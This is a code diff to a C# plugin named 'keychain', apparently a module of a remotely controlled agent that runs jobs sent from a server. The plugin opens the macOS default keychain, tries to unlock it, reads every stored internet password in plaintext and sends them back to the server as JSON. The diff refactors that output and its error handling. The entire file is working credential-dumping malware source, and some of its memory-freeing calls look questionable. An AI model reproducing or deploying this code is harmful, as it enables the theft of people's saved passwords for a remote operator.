@@ -1,11 +1,35 @@
 ﻿using Agent.Interfaces;
-using System.Text.Json;
 using Agent.Models;
 using System.Runtime.InteropServices;
 using System.Text;
+using System.Text.Json.Serialization;
 
 namespace Agent
 {
+    internal sealed class KeychainItemOutput
+    {
+        [JsonPropertyName("password")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public string? Password { get; set; }
+
+        [JsonPropertyName("error")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public string? Error { get; set; }
+    }
+
+    internal sealed class KeychainOutput
+    {
+        [JsonPropertyName("items")]
+        public List<KeychainItemOutput> Items { get; set; } = new();
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(KeychainOutput))]
+    [JsonSerializable(typeof(KeychainItemOutput))]
+    internal partial class KeychainOutputJsonContext : JsonSerializerContext
+    {
+    }
+
     public class Plugin : IPlugin
     {
         public string Name => "keychain";
@@ -18,37 +42,35 @@ namespace Agent
 
         public async Task Execute(ServerJob job)
         {
-            messageManager.AddTaskResponse(new TaskResponse()
-            {
-                task_id = job.task.id,
-                user_output = DisplayKeychainContents(),
-                completed = true
-            });
-        }
-        public string DisplayKeychainContents()
-        {
             IntPtr keychain = IntPtr.Zero;
-            StringBuilder sb = new StringBuilder();
-
             try
             {
-                // Unlock the default keychain
-                if (Native.SecKeychainCopyDefault(ref keychain) == Native.errSecSuccess)
+                if (Native.SecKeychainCopyDefault(ref keychain) != Native.errSecSuccess)
                 {
-                    if (UnlockKeychain(keychain))
-                    {
-                        // Fetch and display keychain items
-                        sb.AppendLine(FetchAndDisplayKeychainItems(keychain));
-                    }
-                    else
-                    {
-                        sb.AppendLine("Failed to unlock the keychain.");
-                    }
+                    messageManager.WriteError(job.task.id, "Failed to get the default keychain.", "keychain_default_failed");
+                    return;
                 }
-                else
+
+                if (!UnlockKeychain(keychain))
                 {
-                    sb.AppendLine("Failed to get the default keychain.");
+                    messageManager.WriteError(job.task.id, "Failed to unlock the keychain.", "keychain_unlock_failed");
+                    return;
                 }
+
+                if (!TryFetchKeychainItems(keychain, out List<KeychainItemOutput> items, out string fetchError))
+                {
+                    messageManager.WriteError(job.task.id, fetchError, "keychain_search_failed");
+                    return;
+                }
+
+                messageManager.WriteJson(
+                    job.task.id,
+                    new KeychainOutput { Items = items },
+                    KeychainOutputJsonContext.Default.KeychainOutput);
+            }
+            catch (Exception ex)
+            {
+                messageManager.WriteError(job.task.id, ex.Message, "keychain_error");
             }
             finally
             {
@@ -57,38 +79,47 @@ namespace Agent
                     Native.SecKeychainItemFreeContent(keychain);
                 }
             }
-            return sb.ToString();
         }
 
-        private bool UnlockKeychain(IntPtr keychain)
+        private static bool UnlockKeychain(IntPtr keychain)
         {
             const int passwordLength = 0; // Keychain password is not required for unlocking
-
             int result = Native.SecKeychainUnlock(keychain, (uint)passwordLength, null, Native.kSecUnlockStateStatus);
-
             return result == Native.errSecSuccess;
         }
 
-        private string FetchAndDisplayKeychainItems(IntPtr keychain)
+        private static bool TryFetchKeychainItems(IntPtr keychain, out List<KeychainItemOutput> items, out string error)
         {
+            items = new List<KeychainItemOutput>();
+            error = string.Empty;
             IntPtr searchRef = IntPtr.Zero;
-            StringBuilder sb = new StringBuilder();
+
             try
             {
-                if (Native.SecKeychainSearchCreateFromAttributes(keychain, Native.kSecClassInternetPassword, IntPtr.Zero, ref searchRef) == Native.errSecSuccess)
+                if (Native.SecKeychainSearchCreateFromAttributes(keychain, Native.kSecClassInternetPassword, IntPtr.Zero, ref searchRef) != Native.errSecSuccess)
                 {
-                    IntPtr itemRef = IntPtr.Zero;
+                    error = "Failed to create keychain search.";
+                    return false;
+                }
 
-                    while (Native.SecKeychainSearchCopyNext(searchRef, ref itemRef) == Native.errSecSuccess)
+                IntPtr itemRef = IntPtr.Zero;
+                while (Native.SecKeychainSearchCopyNext(searchRef, ref itemRef) == Native.errSecSuccess)
+                {
+                    try
                     {
-                        sb.AppendLine(DisplayKeychainItemContent(itemRef));
-                        Native.SecKeychainItemFreeContent(itemRef);
+                        items.Add(ReadKeychainItem(itemRef));
+                    }
+                    finally
+                    {
+                        if (itemRef != IntPtr.Zero)
+                        {
+                            Native.SecKeychainItemFreeContent(itemRef);
+                            itemRef = IntPtr.Zero;
+                        }
                     }
                 }
-                else
-                {
-                    sb.AppendLine("Failed to create keychain search.");
-                }
+
+                return true;
             }
             finally
             {
@@ -97,28 +128,28 @@ namespace Agent
                     Native.SecKeychainItemFreeContent(searchRef);
                 }
             }
-            return sb.ToString();
         }
 
-        private string DisplayKeychainItemContent(IntPtr itemRef)
+        private static KeychainItemOutput ReadKeychainItem(IntPtr itemRef)
         {
             int length = 0;
             IntPtr data = IntPtr.Zero;
-            StringBuilder sb = new StringBuilder();
             try
             {
                 if (Native.SecKeychainItemCopyContent(itemRef, ref length, ref data) == Native.errSecSuccess)
                 {
                     byte[] passwordBytes = new byte[length];
                     Marshal.Copy(data, passwordBytes, 0, length);
+                    return new KeychainItemOutput
+                    {
+                        Password = Encoding.UTF8.GetString(passwordBytes),
+                    };
+                }
 
-                    string password = Encoding.UTF8.GetString(passwordBytes);
-                    sb.AppendFormat($"Keychain Item Password: {password}" + Environment.NewLine);
-                }
-                else
+                return new KeychainItemOutput
                 {
-                    sb.AppendLine("Failed to copy keychain item content.");
-                }
+                    Error = "Failed to copy keychain item content.",
+                };
             }
             finally
             {
@@ -127,8 +158,6 @@ namespace Agent
                     Native.SecKeychainItemFreeContent(data);
                 }
             }
-
-            return sb.ToString();
         }
     }
 }
